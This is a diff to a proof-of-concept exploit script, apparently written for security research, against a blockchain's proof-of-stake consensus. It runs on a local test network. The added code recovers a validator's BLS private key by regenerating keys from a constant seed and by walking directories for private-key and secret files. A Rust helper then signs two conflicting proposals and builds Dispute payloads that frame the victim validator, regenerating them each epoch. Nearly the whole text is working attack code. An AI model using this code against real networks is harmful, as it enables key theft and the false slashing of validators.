@@ -16,6 +16,36 @@
 # PHASE 2  live 4-node localnet confirmation (RACE17 injection machinery)
 #
 # Usage: ./poc.sh            POC_PHASE2=0 ./poc.sh   (skip the network phase)
+#
+# v2 — Phase 2 unblocked. Two surgical fixes over the first run (Phase 1
+#      untouched, byte-identical):
+#   1. leadc_payload_gen now signs through ValidatorSigner::new + sign (the
+#      draft called BLSPrivateKey::sign directly, which returns
+#      Result<BLS12381Signature> — a type mismatch against ConsensusSignature;
+#      that was the single compile error, plus an unused `PrivateKey` import
+#      warning).
+#   2. The victim's key IS exposed on disk. Upstream util.py
+#      (initialize_tg_config / set_node_pos_config) writes one private key
+#      file per validator to <tmpdir>/private_keys/<n> and copies node n's
+#      key to <datadir>/blockchain_data/net_config/pos_key (config:
+#      pos_private_key_path). find_private_key reads those. Also: the default
+#      --initial-seed is deterministic ("0"*64), so two localnets started
+#      from the same framework produce IDENTICAL validator key sets — the
+#      two-chain key-reuse premise needs no key copying at all.
+#
+# v3 — after the 2026-12-24 run (phase2.txt). Ground truth from the
+#      pos-genesis-tool source (bins/conflux/src/bin/pos-genesis-tool.rs):
+#   a. Key generation uses StdRng::from_seed([0u8; 32]) — a CONSTANT seed.
+#      --initial-seed / --chain-id do NOT influence the keys (they only steer
+#      committee election), so an offline `random` regen reproduces the live
+#      localnet keys exactly; the regen is only accepted when its PUBLIC
+#      keys match the live genesis records (proven pairing, not assumed).
+#   b. save_pri_key (diem_crypto::key_file) writes an EMPTY-PASSWORD-
+#      ENCRYPTED PKCS#8 DER file to ./private_keys/<i>, relative to the
+#      tool's CWD — never hex. leadc_payload_gen gains a --keyfile mode
+#      that decrypts it with load_pri_key(path, []).
+#   c. Helper E0382 fixed (bls/vrf were moved into both payloads; latent in
+#      v1 because type-checking aborted before borrow-check could run).
 # ============================================================================
 set -euo pipefail
 ROOT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
@@ -46,6 +76,20 @@ command -v cargo >/dev/null || { echo "ERROR: cargo missing"; exit 1; }
 CRATE_NAME="$(awk -F\" '/^name[[:space:]]*=/{print $2; exit}' "$EXECUTOR_DIR/Cargo.toml" | tr '-' '_')"
 CRATE_NAME="${CRATE_NAME:-executor}"
 echo "      executor crate = $CRATE_NAME"
+# v2 preflight: the construction path used by leadc_payload_gen must exist.
+VS="$ROOT_DIR/crates/pos/types/types/src/validator_signer.rs"
+for pat in "pub fn new(" "pub fn sign<" "pub fn public_key("; do
+  grep -q "$pat" "$VS" 2>/dev/null || {
+    echo "[!] ValidatorSigner $pat not found in this checkout."
+    echo "    Actual constructors/sign methods:"
+    grep -n "pub fn " "$VS" 2>/dev/null | head -10
+    echo "    Paste that output; the helper's signing path must be adapted."
+    exit 1
+  }
+done
+grep -n "pub fn new(\|pub fn sign<\|pub fn public_key(" "$VS" | head -3
+VC="$ROOT_DIR/crates/pos/types/types/src/validator_config.rs"
+grep -n "ConsensusPrivateKey" "$VC" | head -2
 
 # ---------------------------------------------------------------------------
 # [1/6] Static proof: no chain binding anywhere in the evidence graph
@@ -524,22 +568,38 @@ cat > "$ROOT_DIR/tools/leadc_payload_gen/src/main.rs" <<'GEN_EOF'
 //! victim at the same (epoch, round), differing only in the parent QC — i.e.
 //! one proposal from each of two chains that share the validator's key.
 //!
-//! Usage: leadc_payload_gen <bls_pub> <vrf_pub> <epoch> <round> <bls_priv>
-//! The private key is the LOCAL test validator's own key, read from the test
-//! network's genesis material. Nothing here is a forged signature.
+//! Usage: leadc_payload_gen <bls_pub> <vrf_pub> <epoch> <round> --keyfile <p>
+//!    or: leadc_payload_gen <bls_pub> <vrf_pub> <epoch> <round> --hex <priv>
+//!
+//! --keyfile: the key file pos-genesis-tool writes via save_pri_key
+//!   (diem_crypto::key_file) — an EMPTY-PASSWORD-encrypted PKCS#8 DER blob;
+//!   decrypted here with load_pri_key(path, []).
+//! Nothing here is a forged signature: the victim signs both blocks with its
+//! real BLS key, exactly as it does when operating the same key on two
+//! chains. A pairing assert guarantees the key belongs to the named validator.
+//!
+//! v3: (1) sign via ValidatorSigner (v2 fix, kept); (2) bls/vrf are cloned
+//! into the first payload and moved only into the second — v2 tripped E0382
+//! (use of moved value) twice, an error latent in v1 because type-checking
+//! aborted before borrow-check ever ran; (3) --keyfile mode.
 use consensus_types::{
     block::Block, block_data::BlockData, quorum_cert::QuorumCert, vote_data::VoteData,
 };
 use diem_crypto::{
     hash::{CryptoHash, HashValue},
-    PrivateKey, ValidCryptoMaterialStringExt,
+    key_file::load_pri_key,
+    ValidCryptoMaterialStringExt,
 };
 use diem_types::{
     block_info::BlockInfo,
     ledger_info::{LedgerInfo, LedgerInfoWithSignatures},
     term_state::NodeID,
     transaction::{ConflictSignature, DisputePayload, TransactionPayload},
-    validator_config::{ConsensusPublicKey, ConsensusPrivateKey, ConsensusVRFPublicKey},
+    validator_config::{
+        ConsensusPrivateKey, ConsensusPublicKey, ConsensusVRFPrivateKey,
+        ConsensusVRFPublicKey,
+    },
+    validator_signer::ValidatorSigner,
 };
 use std::collections::BTreeMap;
 
@@ -552,8 +612,9 @@ fn chain_qc(seed: [u8; 32], epoch: u64) -> QuorumCert {
 
 fn main() {
     let a: Vec<String> = std::env::args().collect();
-    if a.len() != 6 {
-        eprintln!("Usage: {} <bls_pub> <vrf_pub> <epoch> <round> <bls_priv>", a[0]);
+    if a.len() != 7 || (a[5] != "--keyfile" && a[5] != "--hex") {
+        eprintln!("Usage: {} <bls_pub> <vrf_pub> <epoch> <round> --keyfile <key_file>", a[0]);
+        eprintln!("       {} <bls_pub> <vrf_pub> <epoch> <round> --hex <bls_priv_hex>", a[0]);
         std::process::exit(1);
     }
     let strip = |s: &str| s.trim_start_matches("0x").to_string();
@@ -561,27 +622,40 @@ fn main() {
     let vrf = ConsensusVRFPublicKey::from_encoded_string(&strip(&a[2])).expect("vrf pub");
     let epoch: u64 = a[3].parse().expect("epoch");
     let round: u64 = a[4].parse().expect("round");
-    let sk = ConsensusPrivateKey::from_encoded_string(&strip(&a[5])).expect("bls priv");
+    let sk: ConsensusPrivateKey = if a[5] == "--keyfile" {
+        // pos-genesis-tool saved (ConsensusPrivateKey, ConsensusVRFPrivateKey)
+        // encrypted with an empty password; load_pri_key reverses exactly that.
+        let (sk, _vrf_sk): (ConsensusPrivateKey, ConsensusVRFPrivateKey) =
+            load_pri_key(&a[6], []).expect("load_pri_key with empty password");
+        sk
+    } else {
+        ConsensusPrivateKey::from_encoded_string(&strip(&a[6])).expect("bls priv hex")
+    };
     let addr = NodeID::new(bls.clone(), vrf.clone()).addr;
+
+    // Key-pairing proof: the signer's public key must be the victim's key from
+    // initial_nodes.json. If the key file ever drifted out of order, we fail
+    // loudly instead of producing evidence that cannot verify.
+    let signer = ValidatorSigner::new(addr, sk, None);
+    assert_eq!(signer.public_key(), bls, "private key does not match bls_pub");
 
     let mk = |seed: [u8; 32]| -> Block {
         let bd = BlockData::new_proposal(Vec::new(), addr, round, 1, chain_qc(seed, epoch));
-        let sig = sk.sign(&bd);
+        let sig = signer.sign(&bd);
         Block::new_proposal_from_block_data_and_signature(bd, sig, None)
     };
     let ba = mk([0xA1; 32]);   // chain A's tip
     let bb = mk([0xB2; 32]);   // chain B's tip
     assert_ne!(ba.id(), bb.id());
 
+    // v3: clone into the FIRST payload, move into the second (E0382 fix).
     let payload = TransactionPayload::Dispute(DisputePayload {
-        address: addr, bls_pub_key: bls, vrf_pub_key: vrf,
+        address: addr, bls_pub_key: bls.clone(), vrf_pub_key: vrf.clone(),
         conflicting_votes: ConflictSignature::Proposal((
             bcs::to_bytes(&ba).unwrap(), bcs::to_bytes(&bb).unwrap())),
     });
     let ctrl = TransactionPayload::Dispute(DisputePayload {
-        address: addr,
-        bls_pub_key: ConsensusPublicKey::from_encoded_string(&strip(&a[1])).unwrap(),
-        vrf_pub_key: vrf,
+        address: addr, bls_pub_key: bls, vrf_pub_key: vrf,
         conflicting_votes: ConflictSignature::Proposal((
             bcs::to_bytes(&bb).unwrap(), bcs::to_bytes(&bb).unwrap())),
     });
@@ -647,35 +721,117 @@ def framework_class():
     return LeadCFrame
 
 
-def find_private_key(tmp, info):
-    """Locate the LOCAL test validator's own BLS private key. Returns None if
-    this checkout's genesis material does not expose it -- in that case Phase 2
-    is reported SKIPPED, never as a pass."""
-    for k, v in info.items():
-        if isinstance(v, str) and re.search(r'priv|secret', k, re.I):
-            if len(v.replace("0x", "")) in (64, 96, 128):
-                return v
-    for name in ("pos_config.json", "pos_key", "netkey"):
-        p = os.path.join(tmp, "node0", name)
-        if os.path.isfile(p):
-            try:
-                d = json.load(open(p))
-                for k, v in (d.items() if isinstance(d, dict) else []):
-                    if isinstance(v, str) and re.search(r'priv|secret|consensus', k, re.I):
-                        return v
-            except Exception:
-                pass
+def _dump_key_hunt(tmp):
+    """Print every key-shaped file so a remaining mismatch is visible in one run."""
+    root = os.environ.get("ROOT_DIR", "")
+    print("  key hunt inventory:")
+    for label, d in (("tmpdir", tmp), ("ROOT_DIR", root)):
+        if d and os.path.isdir(d):
+            for cur, dirs, files in os.walk(d):
+                if cur[len(d):].count(os.sep) > 2:
+                    dirs[:] = []
+                    continue
+                hits = [f for f in files
+                        if re.search(r"pos_key|private|secret|netkey", f, re.I)]
+                if hits:
+                    print(f"    [{label}] {cur}: {hits[:8]}")
+    for p in (os.path.join(tmp, "private_keys"),
+              os.path.join(root, "private_keys") if root else None):
+        if p and os.path.isdir(p):
+            print(f"    dir {p}: {sorted(os.listdir(p))[:10]}")
+
+
+def _norm_pk(s):
+    return s.strip().lower().removeprefix("0x")
+
+
+def find_private_key(tmp, infos):
+    """Locate the victim validator's own BLS private key.
+
+    Ground truth (bins/conflux/src/bin/pos-genesis-tool.rs):
+      - Key generation uses StdRng::from_seed([0u8; 32]) — a CONSTANT seed.
+        --initial-seed / --chain-id only steer committee election, NOT keys.
+        So `random` mode always emits the same key sequence: validator i's
+        key is identical on every network this tool generates — the live
+        localnet AND an offline regeneration in a scratch dir.
+      - save_pri_key (diem_crypto::key_file) writes the key as an
+        EMPTY-PASSWORD-encrypted PKCS#8 DER file at ./private_keys/<i>,
+        relative to the tool's CWD. Where that lands depends on this
+        checkout's framework; the helper decrypts it via load_pri_key.
+    Order: (1) provably-paired offline regen (accepted ONLY when the
+    regenerated public key equals the live genesis record 0), (2) the tool's
+    own output on disk, (3) hex inline in genesis records. Returns
+    ("--keyfile", path) / ("--hex", hex) / None (with a full inventory dump)."""
+    root = os.environ.get("ROOT_DIR", "")
+    live_bls = _norm_pk(infos[0]["bls_key"])
+
+    # (1) Offline regeneration with the same binary and mode the framework
+    # used. The public-key comparison PROVES the scratch key file is the
+    # victim's; nothing is assumed.
+    pgt = next((c for c in (
+        os.path.join(root, "build", "release", "pos-genesis-tool"),
+        os.path.join(root, "target", "release", "pos-genesis-tool"),
+    ) if root and os.path.exists(c)), None)
+    scratch = os.path.join(tmp, "_leadc_keygen")
+    if pgt:
+        shutil.rmtree(scratch, ignore_errors=True)
+        os.makedirs(scratch)
+        n = str(max(len(infos), 1))
+        try:
+            subprocess.run(
+                [pgt, "random", "--num-validator", n, "--num-genesis-validator", n],
+                cwd=scratch, check=True, capture_output=True, timeout=120)
+            regen = json.load(open(os.path.join(scratch, "initial_nodes.json")))
+            regen_nodes = regen["initial_nodes"] if isinstance(regen, dict) else regen
+            if regen_nodes and _norm_pk(regen_nodes[0]["bls_key"]) == live_bls:
+                print(f"  DETERMINISTIC KEYGEN MATCH: regenerated public bls_key == "
+                      f"live genesis record 0 (tool: {pgt})")
+                kf = os.path.join(scratch, "private_keys", "0")
+                print(f"  -> victim key file: {kf}")
+                return "--keyfile", kf
+            print("  regen public keys do NOT match the live genesis record "
+                  "(framework used different key material) — falling back to disk probes")
+        except Exception as e:
+            print(f"  offline keygen regen failed: {type(e).__name__}: {e}")
+    else:
+        print("  pos-genesis-tool binary not found for offline regen")
+
+    # (2) The tool's own ./private_keys/<n> output, wherever the framework's
+    # CWD put it, plus per-node copies some checkouts make.
+    for p in (os.path.join(root, "private_keys", "0") if root else None,
+              os.path.join(tmp, "private_keys", "0"),
+              os.path.join(tmp, "node0", "blockchain_data", "net_config", "pos_key")):
+        if p and os.path.isfile(p):
+            raw = open(p, "rb").read()
+            s = raw.decode("utf-8", "ignore").strip()
+            if re.fullmatch(r"(0[xX])?[0-9a-fA-F]{64,128}", s):
+                print(f"  private key source (hex text): {p}")
+                return "--hex", s
+            if len(raw) in (32, 33):
+                print(f"  private key source (raw scalar): {p}")
+                return "--hex", raw[-32:].hex()
+            print(f"  private key file (encrypted/DER, helper decrypts): {p}")
+            return "--keyfile", p
+
+    # (3) Hex inline in genesis records (other checkouts).
+    for rec in infos:
+        for k, v in rec.items():
+            if isinstance(v, str) and re.search(r"priv|secret", k, re.I) \
+                    and re.fullmatch(r"(0[xX])?[0-9a-fA-F]{64,128}", v.strip()):
+                print(f"  private key source: initial_nodes.json field {k!r}")
+                return "--hex", v.strip()
+    _dump_key_hunt(tmp)
     return None
 
 
-def gen(bls, vrf, epoch, rnd, priv):
+def gen(bls, vrf, epoch, rnd, keyarg):
     root = os.environ["ROOT_DIR"]
     tool = next((c for c in (
         os.path.join(root, "build", "release", "leadc_payload_gen"),
         os.path.join(root, "tools", "leadc_payload_gen", "target", "release", "leadc_payload_gen"),
     ) if os.path.exists(c)), None)
     assert tool, "leadc_payload_gen binary not found"
-    out = subprocess.run([tool, bls, vrf, str(epoch), str(rnd), priv],
+    out = subprocess.run([tool, bls, vrf, str(epoch), str(rnd), keyarg[0], keyarg[1]],
                          capture_output=True, text=True, check=True)
     return json.loads(out.stdout.strip())
 
@@ -730,8 +886,8 @@ def test_leadc(network):
     infos = raw["initial_nodes"] if isinstance(raw, dict) else raw
     print(f"genesis records: {len(infos)}; fields on record 0: {sorted(infos[0].keys())}")
 
-    priv = find_private_key(tmp, infos[0])
-    if not priv:
+    keyarg = find_private_key(tmp, infos)
+    if not keyarg:
         print("\nPHASE 2 SKIPPED — the victim's BLS private key is not exposed by")
         print("this checkout's genesis material, so genuine cross-chain Proposals")
         print("cannot be constructed for a live validator. Phase 1 remains the")
@@ -740,17 +896,13 @@ def test_leadc(network):
         return
 
     epoch = int(client.pos_status()["epoch"], 0)
-    g = gen(infos[0]["bls_key"], infos[0]["vrf_key"], epoch, 2, priv)
+    g = gen(infos[0]["bls_key"], infos[0]["vrf_key"], epoch, 2, keyarg)
     victim = g["address"]
     payload, ctrl_payload = g["payload"], g["control_payload"]
     print(f"\nvictim = {victim}")
     print(f"  chain A proposal id : {g['block_a']}")
     print(f"  chain B proposal id : {g['block_b']}")
 
-    addrs = []
-    for v in infos:
-        gg = gen(v["bls_key"], v["vrf_key"], epoch, 2, priv) if False else None
-        addrs.append(None)
     addrs = [victim]
 
     banner("BEFORE EXPLOIT")
@@ -780,7 +932,7 @@ def test_leadc(network):
         e_now = int(client.pos_status()["epoch"], 0)
         if e_now != cur_epoch:
             cur_epoch = e_now
-            g = gen(infos[0]["bls_key"], infos[0]["vrf_key"], cur_epoch, 2, priv)
+            g = gen(infos[0]["bls_key"], infos[0]["vrf_key"], cur_epoch, 2, keyarg)
             payload = g["payload"]
             print(f"    epoch now {cur_epoch} -> payload regenerated", flush=True)
         h = max(by); parent = by[h]
